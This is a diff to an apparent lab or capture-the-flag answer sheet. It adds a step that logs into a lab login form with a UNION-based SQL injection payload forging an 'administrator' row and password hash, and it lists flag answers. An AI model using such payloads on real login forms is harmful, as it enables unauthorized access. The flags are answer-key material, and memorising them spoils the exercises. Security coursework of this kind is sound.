@@ -27,3 +27,16 @@
 ```
 
 > **Answer:** `PJATK{UnionDATA_c72aba9}`
+
+## h 10.4
+```bash
+#Open http://192.168.100.110/sql4/
+#Enter the following values and submit:
+#Username:
+# x' union select 'administrator',md5('pjatk')-- x
+#Password:
+# pjatk
+#Submit the returned flag on the platform
+```
+
+> **Answer:** `PJATK{Everythingmustmatch_198b90b}`
